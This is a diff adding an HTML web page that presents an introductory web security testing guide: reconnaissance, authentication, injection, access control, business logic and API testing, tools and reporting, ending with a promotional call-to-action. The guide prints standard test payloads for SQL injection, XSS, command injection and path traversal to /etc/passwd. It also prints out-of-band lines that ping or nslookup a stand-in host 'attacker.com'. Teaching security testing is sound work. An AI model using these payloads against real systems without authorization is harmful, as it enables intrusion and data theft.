@@ -1,0 +1,464 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Complete Web Security Testing Guide 2024 - Free Resource</title>
+    <meta name="description" content="Comprehensive guide to web security testing covering OWASP Top 10, authentication attacks, injection vulnerabilities, and more. Free resource for security professionals.">
+    <meta name="keywords" content="web security, penetration testing, OWASP, bug bounty, security testing, vulnerability assessment">
+    <meta property="og:title" content="Complete Web Security Testing Guide 2024">
+    <meta property="og:description" content="Comprehensive guide covering OWASP Top 10, authentication attacks, injection vulnerabilities, and more.">
+    <meta property="og:type" content="article">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, sans-serif; line-height: 1.8; color: #333; background: #f8f9fa; }
+        .container { max-width: 900px; margin: 0 auto; padding: 20px; background: white; }
+        header { background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); color: white; padding: 60px 20px; text-align: center; }
+        header h1 { font-size: 2.5em; margin-bottom: 20px; }
+        header p { font-size: 1.2em; opacity: 0.95; }
+        .meta { background: #f8f9fa; padding: 15px; margin: 20px 0; border-left: 4px solid #667eea; }
+        .meta span { display: inline-block; margin-right: 20px; color: #666; }
+        h2 { color: #667eea; margin-top: 40px; margin-bottom: 20px; font-size: 2em; border-bottom: 2px solid #667eea; padding-bottom: 10px; }
+        h3 { color: #764ba2; margin-top: 30px; margin-bottom: 15px; font-size: 1.5em; }
+        p { margin-bottom: 20px; text-align: justify; }
+        ul, ol { margin: 20px 0; padding-left: 30px; }
+        li { margin-bottom: 10px; }
+        code { background: #f4f4f4; padding: 2px 6px; border-radius: 3px; font-family: 'Courier New', monospace; color: #e83e8b; }
+        pre { background: #2d2d2d; color: #f8f8f2; padding: 20px; border-radius: 5px; overflow-x: auto; margin: 20px 0; }
+        pre code { background: transparent; color: #f8f8f2; }
+        .warning { background: #fff3cd; border-left: 4px solid #ffc107; padding: 15px; margin: 20px 0; }
+        .info { background: #d1ecf1; border-left: 4px solid #17a2b8; padding: 15px; margin: 20px 0; }
+        .success { background: #d4edda; border-left: 4px solid #28a745; padding: 15px; margin: 20px 0; }
+        .cta-box { background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); color: white; padding: 40px; text-align: center; margin: 40px 0; border-radius: 10px; }
+        .cta-box h3 { color: white; margin-top: 0; }
+        .cta-button { display: inline-block; background: #ff6b6b; color: white; padding: 15px 40px; text-decoration: none; border-radius: 50px; font-size: 1.1em; font-weight: 600; margin-top: 20px; transition: all 0.3s; }
+        .cta-button:hover { transform: translateY(-2px); box-shadow: 0 4px 15px rgba(0,0,0,0.2); }
+        .toc { background: #f8f9fa; padding: 20px; margin: 20px 0; border-radius: 5px; }
+        .toc h3 { margin-top: 0; }
+        .toc ul { list-style: none; padding-left: 0; }
+        .toc li { margin-bottom: 8px; }
+        .toc a { color: #667eea; text-decoration: none; }
+        .toc a:hover { text-decoration: underline; }
+        footer { background: #2c3e50; color: white; text-align: center; padding: 30px 20px; margin-top: 60px; }
+        @media (max-width: 768px) {
+            header h1 { font-size: 1.8em; }
+            h2 { font-size: 1.5em; }
+            .container { padding: 15px; }
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <h1>Complete Web Security Testing Guide 2024</h1>
+        <p>A comprehensive methodology for finding vulnerabilities in web applications</p>
+    </header>
+
+    <div class="container">
+        <div class="meta">
+            <span>📅 Published: December 2024</span>
+            <span>⏱️ Reading time: 25 min</span>
+            <span>👤 Author: Security Toolkit Pro</span>
+        </div>
+
+        <div class="toc">
+            <h3>📚 Table of Contents</h3>
+            <ul>
+                <li><a href="#introduction">1. Introduction</a></li>
+                <li><a href="#reconnaissance">2. Reconnaissance Phase</a></li>
+                <li><a href="#authentication">3. Authentication Testing</a></li>
+                <li><a href="#injection">4. Injection Vulnerabilities</a></li>
+                <li><a href="#authorization">5. Authorization & Access Control</a></li>
+                <li><a href="#business-logic">6. Business Logic Flaws</a></li>
+                <li><a href="#api-security">7. API Security</a></li>
+                <li><a href="#tools">8. Essential Tools</a></li>
+                <li><a href="#reporting">9. Reporting & Documentation</a></li>
+                <li><a href="#resources">10. Additional Resources</a></li>
+            </ul>
+        </div>
+
+        <h2 id="introduction">1. Introduction</h2>
+        <p>Web security testing is a critical skill in today's digital landscape. This comprehensive guide will walk you through a professional methodology for identifying vulnerabilities in web applications, from initial reconnaissance to final reporting.</p>
+        
+        <div class="info">
+            <strong>💡 Note:</strong> This guide is for educational purposes only. Always obtain proper authorization before testing any web application. Unauthorized testing is illegal and unethical.
+        </div>
+
+        <h3>What You'll Learn</h3>
+        <ul>
+            <li>Professional reconnaissance techniques</li>
+            <li>How to identify authentication vulnerabilities</li>
+            <li>Testing for injection flaws (SQL, XSS, Command Injection)</li>
+            <li>Authorization and access control testing</li>
+            <li>Business logic vulnerability identification</li>
+            <li>API security testing methodology</li>
+            <li>Professional reporting techniques</li>
+        </ul>
+
+        <h2 id="reconnaissance">2. Reconnaissance Phase</h2>
+        <p>Reconnaissance is the foundation of any successful security assessment. This phase involves gathering as much information as possible about the target application.</p>
+
+        <h3>2.1 Passive Reconnaissance</h3>
+        <p>Passive reconnaissance involves gathering information without directly interacting with the target system.</p>
+
+        <h4>Key Activities:</h4>
+        <ul>
+            <li><strong>Search Engine Discovery:</strong> Use Google dorks to find sensitive information</li>
+            <li><strong>Social Media Analysis:</strong> Check LinkedIn, Twitter for employee information</li>
+            <li><strong>Technology Stack Identification:</strong> Use tools like Wappalyzer, BuiltWith</li>
+            <li><strong>Subdomain Enumeration:</strong> Find related subdomains using tools like Sublist3r</li>
+            <li><strong>Directory Discovery:</strong> Use Dirbuster, Gobuster for hidden directories</li>
+        </ul>
+
+        <h4>Google Dorking Examples:</h4>
+        <pre><code># Find login pages
+site:target.com inurl:login
+
+# Find sensitive files
+site:target.com ext:sql | ext:env | ext:log
+
+# Find directory listings
+site:target.com intitle:"index of"</code></pre>
+
+        <h3>2.2 Active Reconnaissance</h3>
+        <p>Active reconnaissance involves directly interacting with the target system to gather information.</p>
+
+        <h4>Key Activities:</h4>
+        <ul>
+            <li><strong>Port Scanning:</strong> Identify open ports and services</li>
+            <li><strong>Service Enumeration:</strong> Determine service versions</li>
+            <li><strong>Web Application Mapping:</strong> Map out all endpoints and functionality</li>
+            <li><strong>Technology Fingerprinting:</strong> Identify frameworks, libraries, versions</li>
+        </ul>
+
+        <h4>Essential Commands:</h4>
+        <pre><code># Port scanning with Nmap
+nmap -sV -sC -oA target_scan target.com
+
+# Directory brute-forcing
+gobuster dir -u https://target.com -w /usr/share/wordlists/dirb/common.txt
+
+# Subdomain enumeration
+sublist3r -d target.com</code></pre>
+
+        <div class="warning">
+            <strong>⚠️ Warning:</strong> Active reconnaissance may be detected by intrusion detection systems. Always ensure you have proper authorization before proceeding.
+        </div>
+
+        <h2 id="authentication">3. Authentication Testing</h2>
+        <p>Authentication is the process of verifying user identity. Vulnerabilities in authentication can lead to unauthorized access to the entire application.</p>
+
+        <h3>3.1 Common Authentication Vulnerabilities</h3>
+        <ul>
+            <li><strong>Weak Password Policies:</strong> Allowing weak passwords or no complexity requirements</li>
+            <li><strong>Brute Force Vulnerabilities:</strong> No rate limiting or account lockout</li>
+            <li><strong>Session Management Issues:</strong> Predictable session tokens, session fixation</li>
+            <li><strong>Multi-Factor Authentication Bypass:</strong> Flaws in 2FA implementation</li>
+            <li><strong>Password Reset Vulnerabilities:</strong> Insecure reset tokens, email enumeration</li>
+        </ul>
+
+        <h3>3.2 Testing Methodology</h3>
+        
+        <h4>Test 1: Password Policy</h4>
+        <pre><code># Try common weak passwords
+password123
+admin123
+123456
+qwerty
+letmein
+
+# Check for minimum length requirements
+# Check for complexity requirements
+# Check for common password blacklists</code></pre>
+
+        <h4>Test 2: Brute Force Protection</h4>
+        <pre><code># Attempt multiple failed logins
+# Check if account gets locked
+# Check if rate limiting is implemented
+# Look for CAPTCHA after failed attempts</code></pre>
+
+        <h4>Test 3: Session Management</h4>
+        <pre><code># Analyze session tokens
+# Check for predictability
+# Test session fixation
+# Verify secure flag on cookies
+# Test session timeout</code></pre>
+
+        <h2 id="injection">4. Injection Vulnerabilities</h2>
+        <p>Injection flaws occur when untrusted data is sent to an interpreter as part of a command or query. These are among the most critical vulnerabilities.</p>
+
+        <h3>4.1 SQL Injection</h3>
+        <p>SQL injection allows attackers to interfere with database queries, potentially accessing, modifying, or deleting data.</p>
+
+        <h4>Testing for SQL Injection:</h4>
+        <pre><code># Basic SQL injection tests
+' OR '1'='1
+' OR '1'='1' --
+' OR '1'='1' /*
+admin' --
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT username,password FROM users--
+
+# Time-based blind SQL injection
+' AND SLEEP(5)--
+' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
+
+# Error-based SQL injection
+' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT version()), 0x7e))--</code></pre>
+
+        <h3>4.2 Cross-Site Scripting (XSS)</h3>
+        <p>XSS allows attackers to inject malicious scripts into web pages viewed by other users.</p>
+
+        <h4>Types of XSS:</h4>
+        <ul>
+            <li><strong>Reflected XSS:</strong> Script is reflected off the web server</li>
+            <li><strong>Stored XSS:</strong> Script is stored on the target server</li>
+            <li><strong>DOM-based XSS:</strong> Vulnerability exists in client-side code</li>
+        </ul>
+
+        <h4>Testing for XSS:</h4>
+        <pre><code># Basic XSS payloads
+<script>alert('XSS')</script>
+<img src=x onerror=alert('XSS')>
+<svg/onload=alert('XSS')>
+javascript:alert('XSS')
+"><script>alert('XSS')</script>
+'><script>alert('XSS')</script>
+
+# Context-specific payloads
+# In HTML context:
+<script>alert('XSS')</script>
+
+# In attribute context:
+" onmouseover="alert('XSS')"
+
+# In JavaScript context:
+'; alert('XSS'); //</code></pre>
+
+        <h3>4.3 Command Injection</h3>
+        <p>Command injection allows attackers to execute arbitrary system commands on the host operating system.</p>
+
+        <h4>Testing for Command Injection:</h4>
+        <pre><code># Basic command injection payloads
+; ls
+| ls
+&& ls
+`ls`
+$(ls)
+
+# Time-based detection
+; sleep 5
+| sleep 5
+&& sleep 5
+
+# Out-of-band detection
+; ping attacker.com
+| nslookup attacker.com</code></pre>
+
+        <h2 id="authorization">5. Authorization & Access Control</h2>
+        <p>Authorization vulnerabilities occur when users can access resources or perform actions they shouldn't be allowed to.</p>
+
+        <h3>5.1 Common Authorization Vulnerabilities</h3>
+        <ul>
+            <li><strong>Insecure Direct Object References (IDOR):</strong> Accessing objects by modifying identifiers</li>
+            <li><strong>Privilege Escalation:</strong> Gaining higher privileges than assigned</li>
+            <li><strong>Missing Function Level Access Control:</strong> Accessing functions without proper authorization</li>
+            <li><strong>Path Traversal:</strong> Accessing files outside the intended directory</li>
+        </ul>
+
+        <h3>5.2 Testing Methodology</h3>
+
+        <h4>Test 1: IDOR</h4>
+        <pre><code># Identify object references in URLs
+https://target.com/user/123
+https://target.com/order/456
+
+# Try accessing other users' data
+https://target.com/user/124
+https://target.com/order/457
+
+# Check API endpoints
+GET /api/users/123
+GET /api/users/124</code></pre>
+
+        <h4>Test 2: Privilege Escalation</h4>
+        <pre><code># Create two accounts with different privilege levels
+# Login as low-privilege user
+# Attempt to access admin functions
+# Try to modify other users' data
+# Check for hidden admin endpoints</code></pre>
+
+        <h4>Test 3: Path Traversal</h4>
+        <pre><code># Test file inclusion parameters
+?page=../../../etc/passwd
+?file=....//....//etc/passwd
+?path=%2e%2e%2f%2e%2e%2fetc%2fpasswd
+
+# Test on different operating systems
+# Linux: /etc/passwd
+# Windows: C:\Windows\System32\drivers\etc\hosts</code></pre>
+
+        <h2 id="business-logic">6. Business Logic Flaws</h2>
+        <p>Business logic vulnerabilities are flaws in the application's workflow that allow attackers to perform unintended actions.</p>
+
+        <h3>6.1 Common Business Logic Vulnerabilities</h3>
+        <ul>
+            <li><strong>Price Manipulation:</strong> Modifying prices in shopping carts</li>
+            <li><strong>Quantity Manipulation:</strong> Negative quantities, decimal quantities</li>
+            <li><strong>Coupon Code Abuse:</strong> Reusing codes, stacking discounts</li>
+            <li><strong>Workflow Bypass:</strong> Skipping steps in multi-step processes</li>
+            <li><strong>Race Conditions:</strong> Exploiting timing vulnerabilities</li>
+        </ul>
+
+        <h3>6.2 Testing Methodology</h3>
+
+        <h4>Test 1: Price Manipulation</h4>
+        <pre><code># Intercept requests with proxy
+# Modify price parameters
+# Try negative prices
+# Try zero prices
+# Check if server validates prices</code></pre>
+
+        <h4>Test 2: Workflow Bypass</h4>
+        <pre><code># Map out the complete workflow
+# Identify all steps
+# Try to skip steps
+# Try to access later steps directly
+# Check if validation occurs at each step</code></pre>
+
+        <h2 id="api-security">7. API Security</h2>
+        <p>APIs are often the backbone of modern web applications. Securing APIs is crucial for overall application security.</p>
+
+        <h3>7.1 Common API Vulnerabilities</h3>
+        <ul>
+            <li><strong>Broken Object Level Authorization (BOLA):</strong> Similar to IDOR but for APIs</li>
+            <li><strong>Broken Authentication:</strong> Weak or missing authentication</li>
+            <li><strong>Excessive Data Exposure:</strong> APIs returning more data than needed</li>
+            <li><strong>Lack of Resources & Rate Limiting:</strong> No protection against abuse</li>
+            <li><strong>Mass Assignment:</strong> Allowing modification of unintended fields</li>
+        </ul>
+
+        <h3>7.2 Testing Methodology</h3>
+
+        <h4>Test 1: API Enumeration</h4>
+        <pre><code># Discover API endpoints
+# Check for API documentation
+# Test different HTTP methods
+# Look for versioning in URLs</code></pre>
+
+        <h4>Test 2: Authentication Testing</h4>
+        <pre><code># Test API key implementation
+# Check for JWT vulnerabilities
+# Test OAuth implementation
+# Verify token expiration</code></pre>
+
+        <h4>Test 3: Data Exposure</h4>
+        <pre><code># Check API responses for sensitive data
+# Look for internal IDs, emails, phone numbers
+# Test if API returns more data than requested
+# Check for mass assignment vulnerabilities</code></pre>
+
+        <h2 id="tools">8. Essential Tools</h2>
+        <p>Having the right tools can significantly improve your efficiency and effectiveness in security testing.</p>
+
+        <h3>8.1 Proxy Tools</h3>
+        <ul>
+            <li><strong>Burp Suite:</strong> Industry standard for web application testing</li>
+            <li><strong>OWASP ZAP:</strong> Free alternative to Burp Suite</li>
+        </ul>
+
+        <h3>8.2 Reconnaissance Tools</h3>
+        <ul>
+            <li><strong>Nmap:</strong> Network scanning and enumeration</li>
+            <li><strong>Sublist3r:</strong> Subdomain enumeration</li>
+            <li><strong>Dirbuster/Gobuster:</strong> Directory brute-forcing</li>
+            <li><strong>Wappalyzer:</strong> Technology identification</li>
+        </ul>
+
+        <h3>8.3 Vulnerability Scanners</h3>
+        <ul>
+            <li><strong>Nikto:</strong> Web server scanner</li>
+            <li><strong>SQLMap:</strong> SQL injection detection and exploitation</li>
+            <li><strong>WPScan:</strong> WordPress vulnerability scanner</li>
+        </ul>
+
+        <h3>8.4 Browser Extensions</h3>
+        <ul>
+            <li><strong>FoxyProxy:</strong> Proxy management</li>
+            <li><strong>Wappalyzer:</strong> Technology detection</li>
+            <li><strong>Cookie Editor:</strong> Cookie manipulation</li>
+        </ul>
+
+        <h2 id="reporting">9. Reporting & Documentation</h2>
+        <p>Professional reporting is crucial for communicating findings effectively to stakeholders.</p>
+
+        <h3>9.1 Report Structure</h3>
+        <ul>
+            <li><strong>Executive Summary:</strong> High-level overview for management</li>
+            <li><strong>Technical Summary:</strong> Detailed findings for technical staff</li>
+            <li><strong>Vulnerability Details:</strong> In-depth analysis of each finding</li>
+            <li><strong>Risk Assessment:</strong> Impact and likelihood analysis</li>
+            <li><strong>Remediation Recommendations:</strong> Steps to fix vulnerabilities</li>
+        </ul>
+
+        <h3>9.2 Vulnerability Documentation</h3>
+        <p>Each vulnerability should include:</p>
+        <ul>
+            <li><strong>Title:</strong> Clear, descriptive name</li>
+            <li><strong>Severity:</strong> Critical, High, Medium, Low, Informational</li>
+            <li><strong>Description:</strong> Detailed explanation of the vulnerability</li>
+            <li><strong>Impact:</strong> What an attacker could achieve</li>
+            <li><strong>Steps to Reproduce:</strong> Clear, step-by-step instructions</li>
+            <li><strong>Evidence:</strong> Screenshots, request/response data</li>
+            <li><strong>Remediation:</strong> Specific recommendations to fix the issue</li>
+            <li><strong>References:</strong> Links to relevant resources (OWASP, CVE, etc.)</li>
+        </ul>
+
+        <h3>9.3 Risk Rating</h3>
+        <p>Use a consistent risk rating methodology such as CVSS (Common Vulnerability Scoring System):</p>
+        <ul>
+            <li><strong>Critical (9.0-10.0):</strong> Immediate action required</li>
+            <li><strong>High (7.0-8.9):</strong> Urgent action needed</li>
+            <li><strong>Medium (4.0-6.9):</strong> Action required</li>
+            <li><strong>Low (0.1-3.9):</strong> Action recommended</li>
+            <li><strong>Informational (0.0):</strong> Best practice recommendations</li>
+        </ul>
+
+        <h2 id="resources">10. Additional Resources</h2>
+        <p>Continue learning and improving your skills with these resources:</p>
+
+        <h3>10.1 Official Standards</h3>
+        <ul>
+            <li><a href="https://owasp.org/www-project-web-security-testing-guide/" target="_blank">OWASP Web Security Testing Guide</a></li>
+            <li><a href="https://owasp.org/www-project-top-ten/" target="_blank">OWASP Top 10</a></li>
+            <li><a href="https://www.first.org/cvss/" target="_blank">CVSS Specification</a></li>
+        </ul>
+
+        <h3>10.2 Practice Platforms</h3>
+        <ul>
+            <li><a href="https://www.hackerone.com/" target="_blank">HackerOne</a> - Bug bounty platform</li>
+            <li><a href="https://www.bugcrowd.com/" target="_blank">Bugcrowd</a> - Bug bounty platform</li>
+            <li><a href="https://tryhackme.com/" target="_blank">TryHackMe</a> - Learning platform</li>
+            <li><a href="https://www.hackthebox.com/" target="_blank">HackTheBox</a> - Practice labs</li>
+        </ul>
+
+        <h3>10.3 Books</h3>
+        <ul>
+            <li>"The Web Application Hacker's Handbook" by Dafydd Stuttard</li>
+            <li>"Web Security for Developers" by Malcolm McDonald</li>
+            <li>"Real-World Bug Hunting" by Peter Yaworski</li>
+        </ul>
+
+        <div class="cta-box">
+            <h3>🚀 Want to Master Web Security?</h3>
+            <p>Get access to our complete collection of professional cybersecurity resources, including courses, templates, and toolkits used by security professionals worldwide.</p>
+            <a href="sales.html" class="cta-button">View Professional Resources →</a>
+        </div>
+    </div>
+
+    <footer>
+        <p>&copy; 2024 Security Toolkit Pro. All rights reserved.</p>
+        <p style="margin-top: 10px; font-size: 0.9em;">For educational purposes only. Use responsibly and ethically.</p>
+    </footer>
+</body>
+</html>
